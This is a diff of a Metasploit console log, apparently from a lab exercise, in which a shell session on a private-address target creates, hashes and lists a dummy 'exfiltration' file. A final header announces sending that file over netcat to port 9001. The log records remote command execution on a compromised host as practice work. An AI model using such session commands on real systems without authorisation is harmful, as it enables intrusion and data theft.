@@ -4,9 +4,9 @@ resource (/tmp/p4.rc)> echo === 4.6 exfiltration: dummy file on the target ===
 === 4.6 exfiltration: dummy file on the target ===
 resource (/tmp/p4.rc)> sessions -i 2 -c "echo CNE417_EXFIL_$(date -u +%Y%m%dT%H%M%SZ) > /tmp/cne417-exfil.txt; cat /tmp/cne417-exfil.txt; sha256sum /tmp/cne417-exfil.txt; ls -l /tmp/cne417-exfil.txt"
 [*] Running 'echo CNE417_EXFIL_$(date -u +%Y%m%dT%H%M%SZ) > /tmp/cne417-exfil.txt; cat /tmp/cne417-exfil.txt; sha256sum /tmp/cne417-exfil.txt; ls -l /tmp/cne417-exfil.txt' on shell session 2 (192.168.175.135)
-CNE417_EXFIL_20261226T143158Z
-a4db104830e22416c89472d91658d9500af1e3c1e270168a53db12e22af9a8ac  /tmp/cne417-exfil.txt
--rw-r--r-- 1 msfadmin msfadmin 30 2026-12-26 09:31 /tmp/cne417-exfil.txt
+CNE417_EXFIL_20261226T170227Z
+7ae010151878a4dcc77e8982158002e514620492addba591b24533705038d745  /tmp/cne417-exfil.txt
+-rw-r--r-- 1 msfadmin msfadmin 30 2026-12-26 12:02 /tmp/cne417-exfil.txt
 
 resource (/tmp/p4.rc)> echo === 4.6 the same file over netcat to 9001 ===
 [*] exec: echo === 4.6 the same file over netcat to 9001 ===
